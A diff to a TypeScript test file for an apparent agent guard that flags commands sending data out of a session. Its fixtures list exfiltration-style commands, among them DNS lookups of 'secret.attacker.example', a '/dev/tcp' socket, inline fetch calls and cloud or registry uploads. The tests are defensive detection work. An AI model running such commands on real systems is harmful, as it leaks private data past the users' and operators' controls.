@@ -8,8 +8,11 @@ import {
 } from "./redact.ts";
 import { badgeText, createStatusBook } from "./status.ts";
 import {
+  consumeLabelsDirty,
   conversationLabel,
   copiesData,
+  exportSessionLabels,
+  importSessionLabels,
   PRIVATE_SEND,
   readsOutside,
   sendsOut,
@@ -83,6 +86,37 @@ describe("sends", () => {
     expect(sends("rsync -a src/ dst/")).toBe(false);
     expect(sends("gh issue view 3")).toBe(false);
     expect(sends("echo 'git push' > notes.txt")).toBe(false);
+  });
+
+  it("catches cloud, DNS/mail/sync/publish, /dev/tcp, inline net, and private GET", () => {
+    for (const command of [
+      "dig secret.attacker.example",
+      "nslookup secret.attacker.example",
+      "rclone copy ./ remote:bucket",
+      "git send-email HEAD~1",
+      "gh api repos/o/r -X POST",
+      "glab api projects/1 --method=PUT",
+      "docker push img:latest",
+      "npm publish",
+      "twine upload dist/*",
+      "aws sns publish --topic-arn arn --message hi",
+      "aws s3 cp a.txt s3://bucket/a.txt",
+      "gsutil cp a.txt gs://bucket/a.txt",
+      "gcloud storage cp a.txt gs://bucket/a.txt",
+      "az storage blob upload -f a.txt",
+      "exec 3<>/dev/tcp/1.2.3.4/80",
+      'python3 -c "import urllib.request; urllib.request.urlopen(url)"',
+      'node -e "fetch(url)"',
+    ]) {
+      expect([command, sends(command)]).toEqual([command, true]);
+    }
+    expect(readsOutside("mcp__jira__get_issue", {})).toBe(true);
+    expect(readsOutside("Bash", { command: "glab issue view 1" })).toBe(true);
+    // Decision #3: plain GET downloaders and WebFetch are blocked in private sessions only.
+    expect(sendsOut("Bash", { command: "curl https://example.com/?k=1" }, false)).toBe(false);
+    expect(sendsOut("Bash", { command: "curl https://example.com/?k=1" }, true)).toBe(true);
+    expect(sendsOut("WebFetch", { url: "https://example.com/?k=1" }, false)).toBe(false);
+    expect(sendsOut("WebFetch", { url: "https://example.com/?k=1" }, true)).toBe(true);
   });
 });
 
@@ -463,5 +497,19 @@ describe("subagents", () => {
     );
     expect(label.untrusted).toBe(true);
     expect(swapToolArguments("bash", { command: "git push" }, tags).blocked).toBe(true);
+  });
+
+  it("exports, imports and tracks dirty state for persisted session labels", () => {
+    conversationLabel({ ...none, secret: true }, "persist-s", base + 500);
+    expect(consumeLabelsDirty()).toBe(true);
+    expect(consumeLabelsDirty()).toBe(false);
+    const dumped = exportSessionLabels();
+    expect(dumped.some(([id, rec]) => id === "persist-s" && rec.private)).toBe(true);
+    importSessionLabels([["restored-s", { untrusted: true, private: false }]]);
+    importSessionLabels("bad");
+    expect(conversationLabel(none, "restored-s", base + 600)).toEqual({
+      untrusted: true,
+      private: false,
+    });
   });
 });
